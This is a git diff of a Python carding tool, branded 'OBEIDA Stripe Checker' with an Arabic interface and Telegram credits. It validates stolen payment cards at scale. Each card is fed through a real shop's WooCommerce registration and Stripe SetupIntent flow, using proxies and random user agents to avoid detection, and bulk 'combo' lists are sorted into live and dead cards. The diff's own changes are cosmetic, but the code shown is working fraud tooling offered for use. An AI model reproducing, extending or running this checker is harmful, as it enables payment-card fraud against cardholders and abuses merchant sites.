@@ -1,7 +1,7 @@
 """
 ╔══════════════════════════════════════════════════════════════════════╗
 ║  STRIPE SETUPINTENT CHECKER — 𝙊𝘽𝙀𝙄𝘿𝘼 ☠                              ║
-║  المطور: @VT_TS  |  القناة: @Obeidachkbot                                  ║
+║  المطور: @VT_TS  |  القناة: @Obeidachkbot                            ║
 ║  © جميع الحقوق محفوظة                                                ║
 ╚══════════════════════════════════════════════════════════════════════╝
 
@@ -21,16 +21,20 @@ from typing import Any, Dict, List, Optional, Tuple
 try:
     import requests
     from user_agent import generate_user_agent
+    from colorama import Fore, init
+    init(autoreset=True)
 except ImportError:
     import subprocess
-    subprocess.check_call([sys.executable, "-m", "pip", "install", "requests", "user-agent"])
+    subprocess.check_call([sys.executable, "-m", "pip", "install",
+                           "requests", "user-agent", "colorama"])
     import requests
     from user_agent import generate_user_agent
+    from colorama import Fore, init
+    init(autoreset=True)
 
 # ─────────────────── إعدادات ───────────────────
 LINK = "https://pkyboo.com"
 
-# ─────────────────── الألوان (للاستخدام المستقل) ───────────────────
 class C:
     RESET  = "\033[0m"
     BOLD   = "\033[1m"
@@ -47,7 +51,6 @@ class C:
     BG_GRN = "\033[42m"
     BG_BLK = "\033[40m"
 
-# ─────────────────── الشعار ───────────────────
 LOGO = f"""
 {C.CYAN}{C.BOLD}
    ▄▄▄       ▄▄▄▄▄▄▄▄   ▄▄▄▄▄▄▄▄   ▄▄▄▄▄▄▄▄   ▄▄▄▄▄▄▄▄
@@ -58,7 +61,7 @@ LOGO = f"""
  ████▌  ████▌████████▌ ▐████████▌ ▐████████▌ ▐████████▌
   ▀▀     ▀▀  ▀▀▀▀▀▀▀▀   ▀▀▀▀▀▀▀▀   ▀▀▀▀▀▀▀▀   ▀▀▀▀▀▀▀▀
 {C.RESET}
-{C.MAGENTA}{C.BOLD}        ☠  𝙊𝘽𝙀𝙄𝘿𝘼 ☠  CARD CHECKER  ☠{C.RESET}
+{C.MAGENTA}{C.BOLD}        ☠  𝙊𝘽𝙀𝙄𝘿𝘼 ☠  STRIPE CHECKER  ☠{C.RESET}
 {C.YELLOW}   ─────────────────────────────────────────────────────{C.RESET}
 {C.GREEN}   📢 قناة التيليجرام : {C.BOLD}@Obeidachkbot{C.RESET}
 {C.GREEN}   👤 المطور          : {C.BOLD}@VT_TS{C.RESET}
@@ -66,7 +69,6 @@ LOGO = f"""
 {C.GRAY}   ⚡ السرعة     ⚡ الدقة     ⚡ الاحترافية{C.RESET}
 """
 
-# ─────────────────── رسائل الرفض ───────────────────
 DECLINE_MESSAGES = (
     'Your card was declined.',
     'Your card could not be set up for future usage.',
@@ -77,19 +79,17 @@ DECLINE_MESSAGES = (
     'Your card was declined. Your request was in live mode, but used a known test card.',
 )
 
-# ─────────────────── ثوابت عامة للبوت ───────────────────
 STRIPE_CREDIT  = "𝙊𝘽𝙀𝙄𝘿𝘼 ☠ Stripe Checker"
 STRIPE_CHANNEL = "@Obeidachkbot"
 STRIPE_DEV     = "@VT_TS"
 
-# ─────────────────── دوال مساعدة ───────────────────
+
 def find(pattern, text):
     match = re.search(pattern, text)
     return match.group(1) if match else None
 
 
 def classify(result: str):
-    """تصنيف النتيجة — يعيد (status, color, icon)."""
     low = (result or "").lower()
     if result == "Approved":
         return "CHARGED", C.GREEN, "✅"
@@ -103,7 +103,6 @@ def classify(result: str):
 
 
 def classify_simple(result: str):
-    """تصنيف بدون ألوان (للاستخدام في البوت)."""
     low = (result or "").lower()
     if result == "Approved":
         return "CHARGED", "✅"
@@ -117,7 +116,6 @@ def classify_simple(result: str):
 
 
 def _fmt_proxy(p: str) -> str:
-    """تحويل صيغة البروكسي إلى URL."""
     if not p:
         return ""
     p = p.strip()
@@ -132,7 +130,6 @@ def _fmt_proxy(p: str) -> str:
 
 
 def _parse_card(ccx: str) -> Optional[Tuple[str, str, str, str]]:
-    """تحليل البطاقة — يعيد (number, month, year, cvc) أو None."""
     parts = [part.strip() for part in ccx.strip().split('|')]
     if len(parts) != 4:
         return None
@@ -142,20 +139,7 @@ def _parse_card(ccx: str) -> Optional[Tuple[str, str, str, str]]:
     return number, month, year, cvc
 
 
-# ─────────────────── الدالة الرئيسية للفحص ───────────────────
 def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
-    """
-    فحص بطاقة عبر Stripe SetupIntent.
-    نفس المنطق الأصلي — مع دعم بروكسي، timeout، و ProxyError صريح.
-
-    Args:
-        ccx: البطاقة بصيغة card|mm|yy|cvv
-        proxy: بروكسي اختياري (http://host:port)
-        timeout: مهلة كل طلب بالثواني
-
-    Returns:
-        'Approved' أو رسالة الرفض/الخطأ
-    """
     parsed = _parse_card(ccx)
     if not parsed:
         return 'Invalid card format ⚠️'
@@ -168,7 +152,6 @@ def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
         px = _fmt_proxy(proxy)
         session.proxies = {"http": px, "https": px}
 
-    # 1) جلب صفحة my-account
     try:
         page = session.get(f'{LINK}/my-account/', timeout=timeout).text
     except requests.exceptions.ProxyError:
@@ -182,13 +165,10 @@ def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
     except Exception as e:
         return f'Connection error ⚠️ ({type(e).__name__})'
 
-    register_nonce = find(
-        r'name="woocommerce-register-nonce" value="(.*?)"', page
-    )
+    register_nonce = find(r'name="woocommerce-register-nonce" value="(.*?)"', page)
     if not register_nonce:
         return 'Page not found ⚠️'
 
-    # 2) تسجيل حساب جديد
     try:
         session.post(f'{LINK}/my-account/', timeout=timeout, data={
             'username': f'u_{uuid.uuid4().hex[:8]}',
@@ -204,11 +184,8 @@ def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
     except Exception as e:
         return f'Registration error ⚠️ ({type(e).__name__})'
 
-    # 3) جلب صفحة إضافة طريقة الدفع
     try:
-        page = session.get(
-            f'{LINK}/my-account/add-payment-method/', timeout=timeout
-        ).text
+        page = session.get(f'{LINK}/my-account/add-payment-method/', timeout=timeout).text
     except requests.exceptions.ProxyError:
         return 'Proxy error ⚠️'
     except requests.exceptions.RequestException as e:
@@ -230,7 +207,6 @@ def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
     if not ajax_nonce:
         return 'The add key was not found ⚠️'
 
-    # 4) إنشاء payment_method على Stripe
     try:
         stripe_response = session.post(
             'https://api.stripe.com/v1/payment_methods',
@@ -266,7 +242,6 @@ def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
     if not payment_id:
         return 'There is no option to add the Visa card details, or there is a problem with the website ⚠️'
 
-    # 5) تأكيد SetupIntent
     try:
         response = session.post(
             f'{LINK}/wp-admin/admin-ajax.php',
@@ -291,7 +266,6 @@ def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
     except Exception as e:
         return f'Confirm error ⚠️ ({type(e).__name__})'
 
-    # 6) تحليل الرد
     try:
         payload = response.json()
     except ValueError:
@@ -312,11 +286,9 @@ def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 25) -> str:
     return body[:200] if body else 'Empty response ⚠️'
 
 
-# ─────────────────── اسم بديل (توافق) ───────────────────
 check_card = Paymnt
 
 
-# ─────────────────── الفحص اليدوي (واجهة CLI) ───────────────────
 def manual_check():
     print(f"\n{C.CYAN}{C.BOLD}┌─── 🔍 الفحص اليدوي ───┐{C.RESET}")
     print(f"{C.GRAY}  الصيغة: {C.WHITE}رقم|شهر|سنة|CVV{C.RESET}")
@@ -346,7 +318,6 @@ def manual_check():
             print(f"{C.RED}  [خطأ] {error}{C.RESET}\n")
 
 
-# ─────────────────── الفحص الكومبو (واجهة CLI) ───────────────────
 def combo_check():
     print(f"\n{C.CYAN}{C.BOLD}┌─── 📦 الفحص الكومبو ───┐{C.RESET}")
     print(f"{C.GRAY}  الملف يجب أن يحتوي كل سطر: {C.WHITE}رقم|شهر|سنة|CVV{C.RESET}")
@@ -415,7 +386,6 @@ def combo_check():
     print(f"{C.GREEN}  📁 تم الحفظ في: {out_good} / {out_dead}{C.RESET}\n")
 
 
-# ─────────────────── القائمة الرئيسية ───────────────────
 def menu():
     while True:
         os.system('clear' if os.name == 'posix' else 'cls')
